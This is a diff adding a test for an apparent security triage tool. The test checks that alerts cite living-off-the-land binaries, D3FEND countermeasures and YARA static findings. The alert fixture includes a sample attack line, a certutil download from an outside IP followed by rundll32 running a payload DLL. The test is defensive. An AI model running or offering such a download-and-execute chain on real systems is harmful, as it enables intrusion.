@@ -315,3 +315,53 @@ def test_model_and_evidence_text_lose_control_and_direction_characters():
     hidden = "safe" + chr(0x202E) + "txt.exe" + chr(0x2067) + "x" + chr(7)
     cleaned = ai_triage._clean(hidden)
     assert all(ord(character) >= 32 and not 0x202A <= ord(character) <= 0x202E and not 0x2066 <= ord(character) <= 0x2069 for character in cleaned)
+
+
+def test_offline_knowledge_is_cited_lolbins_d3fend_and_static_findings(offline, client, login_as, database, autopsy_case):
+    """Living-off-the-land binaries in an alert, the D3FEND techniques countering its ATT&CK techniques, and a case's
+    static sample analysis are evidence items the triage cites, labelled by kind."""
+    body = {
+        "alerts": [
+            {
+                **ALERT["alerts"][0],
+                "title": "Suspicious download",
+                "description": "certutil.exe -urlcache -f http://198.51.100.8/a.txt then rundll32 payload.dll,Start",
+                "mitre": ["T1105"],
+            }
+        ]
+    }
+    alert_id = _deliver(client, login_as, body=body)
+    login_as("analyst")
+    assert client.post(f"/api/intake/alerts/{alert_id}/ai-triage").status_code == 202
+    _work(offline)
+    run = client.get(f"/api/intake/alerts/{alert_id}/ai-triage").json["run"]
+    kinds = {entry["kind"] for entry in run["citations"].values()}
+    assert {"lolbas", "d3fend"} <= kinds, kinds
+    labels = {entry["label"] for entry in run["citations"].values()}
+    assert {"LOLBin certutil.exe", "LOLBin rundll32.exe"} <= labels
+    assert any(label.startswith("D3FEND D3-") for label in labels)
+    assert {"T1218.011", "T1105"} <= set(run["result"]["attack_ids"])
+    cited = {citation for finding in run["result"]["findings"] for citation in finding["citations"]}
+    assert any(run["citations"][key]["kind"] == "lolbas" for key in cited)
+    # A case with a static analysis record: its verdict and YARA rule become a cited static finding.
+    payload = {
+        "title": "Quick Static Triage | invoice.docm",
+        "method": "quick_static_triage",
+        "filename": "invoice.docm",
+        "sha256": "a" * 64,
+        "verdict": "suspicious",
+        "risk_score": 70,
+        "yara_matches": [{"rule": "Office_Macro_AutoOpen", "tags": []}],
+    }
+    database.execute(
+        "INSERT INTO autopsy_records(case_id, kind, payload, created_by, updated_by, created_at, updated_at) "
+        "VALUES (?, 'analysis', ?, 1, 1, '2026-11-28T00:00:00Z', '2026-11-28T00:00:00Z')",
+        (autopsy_case, json.dumps(payload)),
+    )
+    database.execute("UPDATE incident_cases SET severity = 'high' WHERE id = ?", (autopsy_case,))
+    assert client.post(f"/api/cases/{autopsy_case}/ai-triage").status_code == 202
+    _work(offline)
+    run = client.get(f"/api/cases/{autopsy_case}/ai-triage").json["run"]
+    static = [entry for entry in run["citations"].values() if entry["kind"] == "static"]
+    assert static and "YARA Office_Macro_AutoOpen" in static[0]["text"] and "risk 70/100" in static[0]["text"]
+    assert run["result"]["verdict"] == "true_positive"
